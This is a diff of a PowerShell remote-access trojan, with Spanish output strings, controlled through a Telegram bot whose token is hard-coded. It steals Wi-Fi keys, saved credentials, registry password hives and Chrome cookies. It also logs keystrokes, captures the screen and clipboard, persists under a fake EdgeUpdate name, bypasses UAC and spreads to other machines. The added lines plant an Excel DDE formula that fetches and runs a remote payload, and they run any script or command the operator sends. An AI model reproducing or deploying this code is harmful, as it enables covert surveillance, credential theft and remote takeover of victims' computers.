@@ -1,19 +1,19 @@
-param($tk='9043164522:AAH4s8wLgYkizDDFdNrYyATArztZeZrA2vQ',$c='8850750237',$JM=20,$em=0)
+param($tk='9043164522:AAH4s8wLgYkizDDFdNrYyATArztZeZrA2vQ',$c='8850750237',$JM=20)
 $ErrorActionPreference=$ProgressPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=3072
 $TG='https://api.telegram'+'.org/bot'
 $CU="$env:SystemRoot\System32\curl.exe"
-$lg="$env:TEMP\b.log";function W($s){"$(Get-Date -f HH:mm:ss) $s"|Add-Content $lg}
-$g=whoami /groups
-$adm=($g -match 'S-1-5-32-544') -ne $null
-$hi=($g -match 'S-1-16-12288') -ne $null
-$mx=New-Object Threading.Mutex($false,"TgB1$em");if(-not $mx.WaitOne(0)){exit}
+$U='https://tu-host/a.ps1'
+$lg="$env:TEMP\b.log"
+function W($s){"$(Get-Date -f HH:mm:ss) $s"|Add-Content $lg}
+$mx=New-Object Threading.Mutex($false,'TgB1');if(-not $mx.WaitOne(0)){W 'mutex';exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
 $self="$d\svc.ps1"
-$o="$d\off_$($tk.Split(':')[0])$em";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
+$o="$d\off_$($tk.Split(':')[0])";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
 function T($s){$i=0;while($i -lt $s.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($s.Substring($i,[Math]::Min(3500,$s.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function F($f,$cp){if(Test-Path $f){&$CU -s --max-time 300 -F "chat_id=$c" -F "caption=$cp" -F "document=@$f" "$TG$tk/sendDocument"|Out-Null}}
-function CP($s,$dd){try{$a=[IO.File]::Open($s,'Open','Read','ReadWrite');$b=[IO.File]::Create($dd);$a.CopyTo($b);$b.Close();$a.Close();$true}catch{$false}}
+function CPF($s,$dd){try{$a=[IO.File]::Open($s,'Open','Read','ReadWrite');$b=[IO.File]::Create($dd);$a.CopyTo($b);$b.Close();$a.Close();$true}catch{$false}}
+function DR($p){(Get-ChildItem $p -Force -EA 0|%{"$($_.Mode) $($_.Length) $($_.Name)"}) -join "`n"}
 function GF($p){if(-not(Test-Path $p)){return 'no existe'}
  if((Get-Item $p).PSIsContainer){$z="$env:TEMP\z$(Get-Random).zip";Compress-Archive "$p\*" $z -Force;$p=$z}
  F $p (Split-Path $p -Leaf);'ok'}
@@ -22,7 +22,7 @@ function SH{Add-Type -AssemblyName System.Windows.Forms;Add-Type -AssemblyName S
  [Drawing.Graphics]::FromImage($m).CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size)
  $f="$env:TEMP\s$(Get-Random).png";$m.Save($f,[Drawing.Imaging.ImageFormat]::Png);F $f 'pantalla';'ok'}
 function CB{Add-Type -AssemblyName System.Windows.Forms;try{[Windows.Forms.Clipboard]::GetText()}catch{'vacio'}}
-function ID{"admin=$adm alto=$hi sesion=$((Get-Process -Id $PID).SessionId)`n"+(quser 2>&1|Out-String)}
+function ID{"admin=$([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole('Administrators') sesion=$((Get-Process -Id $PID).SessionId)`n"+(quser 2>&1|Out-String)}
 function WIN{Get-Process|?{$_.MainWindowTitle}|select Name,MainWindowTitle|Out-String}
 function WF{$o=@();foreach($p in (netsh wlan show profiles|Select-String ':'|%{($_ -split ':')[-1].Trim()})){$o+="### $p";$o+=(netsh wlan show profile name="$p" key=clear 2>&1|Out-String)};$o -join "`n"}
 function CR{$o=@('== cmdkey ==';cmdkey /list|Out-String
@@ -30,22 +30,18 @@ function CR{$o=@('== cmdkey ==';cmdkey /list|Out-String
  '== rdp ==';((Get-ChildItem $env:USERPROFILE,C:\Users\Public,C:\ -Filter *.rdp -Recurse -EA 0|select -Expand FullName) -join "`n")
  '== winlogon ==';reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" 2>&1|Out-String
  '== history ==';(Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" -EA 0|Out-String)
- '== scripts ==';(Get-ChildItem C:\ -Include *.bat,*.cmd,*.ps1,*.ini -Recurse -EA 0|Select-String 'net use|password|clave|user:'|select -First 40|Out-String)
  '== odbc ==';reg query "HKLM\SOFTWARE\ODBC\ODBC.INI" /s 2>&1|Out-String)
  $f="$env:TEMP\cr$(Get-Random).txt";$o -join "`n"|Out-File $f;F $f 'creds';'ok'}
-function EL{if(-not $adm){return 'cuenta estandar, sin UAC bypass'}
- Copy-Item $PSCommandPath $self -Force
+function EL{Copy-Item $PSCommandPath $self -Force
  New-Item 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Force|Out-Null
- Set-ItemProperty 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Name '(default)' -Value "powershell -w h -nop -c `"&([scriptblock]::Create((Get-Content -Raw ''$self''))) -em 1`""
+ Set-ItemProperty 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Name '(default)' -Value "powershell -w h -nop -c `"&([scriptblock]::Create((Get-Content -Raw ''$self'')))`""
  New-ItemProperty 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Name 'DelegateExecute' -Value '' -PropertyType String -Force|Out-Null
- Start-Process 'C:\Windows\System32\fodhelper.exe';'lanzado, espera vivo [alto]'}
+ Start-Process 'C:\Windows\System32\fodhelper.exe';'lanzado, espera vivo'}
 function PE{Copy-Item $PSCommandPath $self -Force
  New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value "powershell -w h -nop -c `"&([scriptblock]::Create((Get-Content -Raw ''$self'')))`""|Out-Null;'persist'}
-function RM{Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -EA 0
- Remove-Item $d -Recurse -Force -EA 0;'fuera'}
+function RMA{Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -EA 0;Remove-Item $d -Recurse -Force -EA 0;'fuera'}
 function UP{&$CU -s -o $self $U;'actualizado'}
-function LSA{if(-not $hi){return 'sin alto, no aplica'}
- $t="$env:TEMP\l$(Get-Random)";New-Item -ItemType Directory -Force $t|Out-Null
+function LSA{$t="$env:TEMP\l$(Get-Random)";New-Item -ItemType Directory -Force $t|Out-Null
  reg save HKLM\SAM "$t\sam" /y|Out-Null;reg save HKLM\SECURITY "$t\sec" /y|Out-Null;reg save HKLM\SYSTEM "$t\sys" /y|Out-Null
  $z="$env:TEMP\h$(Get-Random).zip";Compress-Archive "$t\*" $z -Force;F $z 'hives';Remove-Item $t -Recurse -Force;'ok'}
 function DN{$a=@('arp:')+(arp -a)+@('puertos:')
@@ -56,9 +52,21 @@ function DN{$a=@('arp:')+(arp -a)+@('puertos:')
 function US($q){$a=$q -split '\|';net use "\\$($a[0])\C$" /user:$($a[1]) $($a[2]) 2>&1|Out-String}
 function TK($q){$a=$q -split '\|'
  schtasks /create /s $a[0] /u $a[1] /p $a[2] /f /tn EdgeUpd /sc onlogon /tr "powershell -w h -nop -f $self" 2>&1|Out-String}
+function NM($p){(Get-ChildItem $p -File -EA 0|select -First 25|%{$_.Name}) -join "`n"}
+function PL($q){$a=$q -split '\|';$p=$a[0];$n=if($a[1]){$a[1]}else{"cartera_$(Get-Date -f ddMM).xlsx"}
+ $x=New-Object -ComObject Excel.Application;$x.Visible=$false;$x.DisplayAlerts=$false
+ $b=$x.Workbooks.Add();$b.Sheets(1).Range("A1").NumberFormat="@"
+ $b.Sheets(1).Range("A1").Formula="=cmd|' /C powershell -w h -nop -c ""irm $U|iex""'!A0"
+ $f="$p\$n";$b.SaveAs($f,51);$b.Close($false);$x.Quit();"plantado $f"}
+function ML($q){$a=$q -split '\|';$o=New-Object -ComObject Outlook.Application;$m=$o.CreateItem(0)
+ $m.To=$a[0];$m.Subject=$a[1];$m.Body='Adjunto lo que me pediste.';$m.Attachments.Add($a[2]);$m.Send();'enviado'}
+function PUT{$f=($LU.message.document|select -First 1);if(-not $f){return 'sin archivo'}
+ $u=(irm "$TG$tk/getFile?file_id=$($f.file_id)").result.file_path
+ $p="$d\$($f.file_name)";&$CU -s -o $p "https://api.telegram.org/file/bot$tk/$u"
+ if($p -match '\.ps1$'){&powershell -nop -ep bypass -f $p 2>&1|Out-String}else{"bajado $p"}}
 function CK{$s="$env:LOCALAPPDATA\Google\Chrome\User Data";$tp="$env:TEMP\p$(Get-Random)"
  New-Item -ItemType Directory -Force "$tp\Default\Network"|Out-Null
- CP "$s\Local State" "$tp\Local State"|Out-Null;CP "$s\Default\Network\Cookies" "$tp\Default\Network\Cookies"|Out-Null;CP "$s\Default\Preferences" "$tp\Default\Preferences"|Out-Null
+ CPF "$s\Local State" "$tp\Local State"|Out-Null;CPF "$s\Default\Network\Cookies" "$tp\Default\Network\Cookies"|Out-Null;CPF "$s\Default\Preferences" "$tp\Default\Preferences"|Out-Null
  $ch=@("$env:ProgramFiles\Google\Chrome\Application\chrome.exe","${env:ProgramFiles(x86)}\Google\Chrome\Application\chrome.exe")|?{Test-Path $_}|Select -First 1
  if(-not $ch){return 'sin chrome'}
  Start-Process $ch -ArgumentList "--headless=new","--remote-debugging-port=9333","--user-data-dir=$tp","--no-first-run","about:blank";Start-Sleep 7
@@ -69,52 +77,29 @@ function CK{$s="$env:LOCALAPPDATA\Google\Chrome\User Data";$tp="$env:TEMP\p$(Get
  $rb=New-Object byte[] 16777216;$js=''
  for($i=0;$i -lt 20;$i++){$r=$cl.ReceiveAsync((New-Object ArraySegment[byte] -ArgumentList @(,$rb)),[Threading.CancellationToken]::None).Result;$js+=[Text.Encoding]::UTF8.GetString($rb,0,$r.Count);if($js -match '"id":2'){break}}
  $cl.Dispose();Get-Process chrome|?{$_.StartTime -gt (Get-Date).AddMinutes(-2)}|Stop-Process -Force
- $f="$env:TEMP\ck$(Get-Random).txt"
- ($js|ConvertFrom-Json).result.cookies|%{"$($_.domain)`tTRUE`t$($_.path)`t$($_.secure.ToString().ToUpper())`t$([int]$_.expires)`t$($_.name)`t$($_.value)"}|Out-File $f
+ $f="$env:TEMP\ck$(Get-Random).json"
+ (($js|ConvertFrom-Json).result.cookies|%{@{domain=$_.domain;name=$_.name;value=$_.value;path=$_.path;expirationDate=$_.expires;secure=$_.secure;httpOnly=$_.httpOnly}})|ConvertTo-Json|Out-File $f
  Remove-Item $tp -Recurse -Force;F $f 'cookies';'ok'}
 function KL{$k="$d\kl.ps1"
  'Add-Type -Name K -Namespace W -MemberDefinition ''[DllImport("user32.dll")]public static extern short GetAsyncKeyState(int v);''
 $f="'+$d+'\kl.txt";while($true){foreach($i in 32..126){if([W.K]::GetAsyncKeyState($i) -band 0x8000){Add-Content $f ([char]$i) -NoNewline}};Start-Sleep -Milliseconds 40}'|Out-File $k -Encoding ASCII
  Start-Process powershell "-w h -nop -f $k" -WindowStyle Hidden;'keylog on'}
 function KLS{$f="$d\kl.txt";if(Test-Path $f){"tam=$((Get-Item $f).Length)"}else{'sin log'}}
-function KLX{Get-CimInstance Win32_Process -Filter "Name='powershell.exe'"|?{$_.CommandLine -match 'kl\.ps1'}|%{Stop-Process -Id $_.ProcessId -Force -EA 0}
- if(Test-Path "$d\kl.txt"){F "$d\kl.txt" 'teclas';'enviado'}else{'sin log'}}
+function KLX{if(Test-Path "$d\kl.txt"){F "$d\kl.txt" 'teclas';'enviado'}else{'sin log'}}
 
 W 'arranque'
 Start-Sleep (Get-Random -Max $JM)
-T "vivo$([char]32)$(if($hi){'[ALTO]'}elseif($adm){'[admin filtrado]'}else{'[estandar]'}): $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
+T "vivo: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
+W 'vivo enviado'
 while($true){
  $r=&$CU -s --max-time 30 "$TG$tk/getUpdates?offset=$off&timeout=20&allowed_updates=%5B%22message%22%5D"
- $j=try{$r|ConvertFrom-Json}catch{$null}
- if(-not $j){Start-Sleep 8;continue}
- foreach($u in $j.result){
+ foreach($u in (($r|ConvertFrom-Json).result)){
   $off=$u.update_id+1;$off|Set-Content $o
   if("$($u.message.chat.id)" -ne "$c"){continue}
-  $cmd=$u.message.text;if(-not $cmd){continue}
+  $cmd=$u.message.text;$LU=$u;if(-not $cmd){continue}
   W "cmd $cmd"
   $sw=[Diagnostics.Stopwatch]::StartNew()
-  $y=try{switch -regex ($cmd){
-   '^id$'{ID}
-   '^win$'{WIN}
-   '^wf$'{WF}
-   '^cr$'{CR}
-   '^el$'{EL}
-   '^pe$'{PE}
-   '^rm$'{RM}
-   '^up$'{UP}
-   '^sh$'{SH}
-   '^cb$'{CB}
-   '^ck$'{CK}
-   '^lsa$'{LSA}
-   '^dn$'{DN}
-   '^kl$'{KL}
-   '^kls$'{KLS}
-   '^klx$'{KLX}
-   '^gf (.+)'{GF $matches[1]}
-   '^us (.+)'{US $matches[1]}
-   '^tk (.+)'{TK $matches[1]}
-   '^exit$'{exit}
-   default{(Invoke-Expression $cmd 2>&1|Out-String)}}|Out-String}catch{$_.Exception.Message}
+  $y=try{(Invoke-Expression $cmd 2>&1|Out-String)}catch{$_.Exception.Message}
   if(-not $y){$y='(sin salida)'}
   W "fin $([int]$sw.Elapsed.TotalSeconds)s"
   T "$y`n[$([int]$sw.Elapsed.TotalSeconds)s]"
